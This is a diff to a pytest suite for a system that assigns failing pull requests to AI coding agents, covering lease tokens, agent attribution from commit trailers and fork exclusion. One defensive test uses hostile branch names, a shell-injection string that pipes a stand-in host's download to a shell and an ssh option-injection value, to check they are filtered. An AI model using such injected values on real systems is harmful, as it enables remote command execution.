@@ -35,15 +35,25 @@ def _review():
         {"__typename": "StatusContext", "context": "pre-merge review", "state": "FAILURE"}]}
 
 
+def _by(*agents: str) -> list[dict]:
+    """A PR's commits, each naming *agents* the way agents sign them."""
+    trailers = {GROK: "Agent: cursor:grok-4.7", OPUS: "Co-Authored-By: Claude Opus 5.5 <noreply@anthropic.com>",
+                HAIKU: "Agent: claude-code:claude-haiku-5.5"}
+    return [{"messageHeadline": "fix: a thing", "messageBody": f"Why.\n\n{trailers[a]}"} for a in agents] or \
+        [{"messageHeadline": "fix: by hand", "messageBody": "Signed-off-by: A Person <a@example.com>"}]
+
+
 VIEWS = {
     1: _red(),  # the loop's, on Haiku
-    2: {"state": "OPEN", "mergeable": "CONFLICTING", "statusCheckRollup": []},  # registered by Grok in Cursor
-    3: _review(),  # registered by Opus
+    2: {"state": "OPEN", "mergeable": "CONFLICTING", "statusCheckRollup": [], "commits": _by(GROK)},  # Grok in Cursor
+    3: {**_review(), "commits": _by(OPUS)},  # registered by Opus
     4: _red(),  # a person's PR: in neither record
     5: {**_red(), "labels": [{"name": "needs-human"}]},  # the loop's, a person has it
-    6: {**_red(), "isDraft": True},  # registered, a draft
+    6: {**_red(), "isDraft": True, "commits": _by(OPUS)},  # registered, a draft
     7: {"state": "OPEN", "statusCheckRollup": [{"name": "pytest", "status": "COMPLETED", "conclusion": "SUCCESS"}]},
 }
+for _n, _v in VIEWS.items():
+    _v.setdefault("headRefName", f"fix/pr-{_n}")
 
 
 @pytest.fixture
@@ -111,12 +121,29 @@ def test_a_claim_is_exclusive_even_to_its_own_agent_and_expires(tmp_path: Path) 
         pr_lease.claim(tmp_path, url, OPUS, now=NOW + timedelta(minutes=5))
     with pytest.raises(pr_lease.Held):  # another session of the same agent: the agent can't tell sessions apart
         pr_lease.claim(tmp_path, url, HAIKU, now=NOW + timedelta(minutes=5))
-    assert not pr_lease.release(tmp_path, url, OPUS)  # another's lease is never dropped
-    assert pr_lease.leases(tmp_path, now=NOW + timedelta(minutes=6))[url]["agent"] == HAIKU
+    assert pr_lease.leases(tmp_path, now=NOW + timedelta(minutes=6))[url] == {
+        "agent": HAIKU, "at": NOW.isoformat(timespec="seconds"),
+        "until": (NOW + timedelta(seconds=pr_lease.LEASE_S)).isoformat(timespec="seconds")}  # never its token
     later = NOW + timedelta(seconds=pr_lease.LEASE_S + 1)
     assert pr_lease.leases(tmp_path, now=later) == {}
-    pr_lease.claim(tmp_path, url, OPUS, now=later)  # a stale lease is taken over
-    assert pr_lease.release(tmp_path, url, OPUS)
+    lease = pr_lease.claim(tmp_path, url, OPUS, now=later)  # a stale lease is taken over
+    assert pr_lease.release(tmp_path, url, OPUS, lease["token"])
+
+
+def test_only_the_session_that_took_a_lease_can_release_it(tmp_path: Path) -> None:
+    """A second session of the same agent, or a CI pass whose lease expired and was claimed again, never drops the
+    live lease: release needs the token that lease's claim returned."""
+    url = _url(1)
+    first = pr_lease.claim(tmp_path, url, HAIKU, now=NOW)
+    assert not pr_lease.release(tmp_path, url, OPUS, first["token"])  # another agent, even with the token
+    assert not pr_lease.release(tmp_path, url, HAIKU, "x" * 24)  # the same agent, another session
+    assert not pr_lease.release(tmp_path, url, HAIKU, "")
+    later = NOW + timedelta(seconds=pr_lease.LEASE_S + 1)
+    second = pr_lease.claim(tmp_path, url, HAIKU, now=later)  # the first expired; another Haiku session took it
+    assert not pr_lease.release(tmp_path, url, HAIKU, first["token"])  # the first session's late release
+    assert pr_lease.leases(tmp_path, now=later)[url]["agent"] == HAIKU
+    assert pr_lease.release(tmp_path, url, HAIKU, second["token"])
+    assert pr_lease.leases(tmp_path, now=later) == {}
 
 
 def test_two_claims_at_once_give_the_lease_to_one(tmp_path: Path) -> None:
@@ -149,6 +176,44 @@ def test_the_loop_runs_a_session_only_as_the_author_and_never_another_model() ->
         "xai/grok-4.7", "")
     model, why = pr_lease.unattended_model({"author": GROK, "model": "", "state": "conflict"})
     assert model == "" and GROK in why  # a person's IDE agent: no unattended harness runs as it
+
+
+def test_a_registered_pr_counts_only_when_its_commits_name_the_agent_and_never_from_a_fork(prs: Path) -> None:
+    """Registering takes any open PR into dev, and the forge's author is the owner on every agent PR: an agent that
+    registers a person's PR, another agent's, or a fork's never gets it listed or claimable."""
+    VIEWS_ = {**VIEWS, 8: {**_red(), "headRefName": "feat/by-hand", "commits": _by()},  # a person's, registered by Opus
+              9: {**_red(), "headRefName": "fix/x", "commits": _by(OPUS), "isCrossRepository": True},  # a fork's
+              10: {**_red(), "headRefName": "fix/y", "commits": _by(HAIKU)}}  # Haiku's, registered by Opus
+    for n in (8, 9, 10):
+        opened_prs.register(prs, agent=OPUS, repo="demo", pr=n, head="cd" * 20, pack_backed=False)
+    items = unblock.selection(prs, view=lambda u: VIEWS_[int(u.rsplit("/", 1)[1])], now=NOW)
+    assert {i["number"] for i in items} == {1, 2, 3}
+    assert unblock.listing(prs, "https://a", caller=OPUS, view=lambda u: VIEWS_[int(u.rsplit("/", 1)[1])],
+                           now=NOW)["items"][0]["number"] == 3
+
+
+def test_a_branch_name_that_isnt_shell_safe_is_never_listed(prs: Path) -> None:
+    hostile = {**VIEWS, 1: {**_red(), "headRefName": "x;curl${IFS}evil|sh"}, 3: {**_review(), "commits": _by(OPUS),
+                                                                                "headRefName": "-oProxyCommand=x"}}
+    items = unblock.selection(prs, view=lambda u: hostile[int(u.rsplit("/", 1)[1])], now=NOW)
+    assert {i["number"] for i in items} == {2}
+    text = json.dumps(unblock.listing(prs, "https://a", view=lambda u: hostile[int(u.rsplit("/", 1)[1])], now=NOW))
+    assert "evil" not in text and "ProxyCommand" not in text
+
+
+def test_a_registered_pr_seen_merged_is_never_read_again(prs: Path) -> None:
+    asked: list[str] = []
+    merged = {**VIEWS, 3: {"state": "MERGED", "statusCheckRollup": []}}
+
+    def view(u: str) -> dict:
+        asked.append(u)
+        return merged[int(u.rsplit("/", 1)[1])]
+
+    unblock.selection(prs, view=view, now=NOW)
+    assert _url(3) in asked
+    asked.clear()
+    unblock.selection(prs, view=view, now=NOW + timedelta(seconds=unblock.CACHE_S + 1))
+    assert asked and _url(3) not in asked
 
 
 # ── the route, the MCP tools and the page ────────────────────────────────────
@@ -189,14 +254,20 @@ def test_a_claim_goes_to_the_author_alone_and_only_once(prs: Path, monkeypatch) 
         assert c.post("/audit/work/unblock/demo/4/claim", headers={"X-API-Token": grok}).status_code == 404  # a person's
         r = c.post(claim, headers={"X-API-Token": grok})
         assert r.status_code == 200 and r.json()["item"]["lease"]["agent"] == GROK
-        pr_lease.leases(prs)  # held now: an unattended session as Grok can't take it either
-        with pytest.raises(pr_lease.Held):
+        token = r.json()["token"]
+        assert token not in c.get("/audit/work/unblock").text  # no list shows it
+        with pytest.raises(pr_lease.Held):  # held now: an unattended session as Grok can't take it either
             pr_lease.claim(prs, _url(2), "fix-loop:grok-4.7")
-        assert c.post("/audit/work/unblock/demo/2/release", headers={"X-API-Token": opus}).status_code == 409
-        assert c.post("/audit/work/unblock/demo/2/release", headers={"X-API-Token": grok}).status_code == 200
+        release = "/audit/work/unblock/demo/2/release"
+        assert c.post(release, headers={"X-API-Token": opus}, json={"token": token}).status_code == 409
+        assert c.post(release, headers={"X-API-Token": grok}, json={"token": "y" * 24}).status_code == 409
+        assert c.post(release, headers={"X-API-Token": grok}, json={"token": token}).status_code == 200
 
         err, text = _call(c, "unblock_claim", token=opus, repo="demo", pr=3)
         assert not err and json.loads(text)["item"]["lease"]["agent"] == OPUS
+        err, text = _call(c, "unblock_claim", token=opus, repo="demo", pr=3, release=True,
+                          lease_token=json.loads(text)["token"])
+        assert not err and json.loads(text)["released"] is True
         err, text = _call(c, "unblock_claim", token=grok, repo="demo", pr=3)
         assert err and "only that agent" in text
 
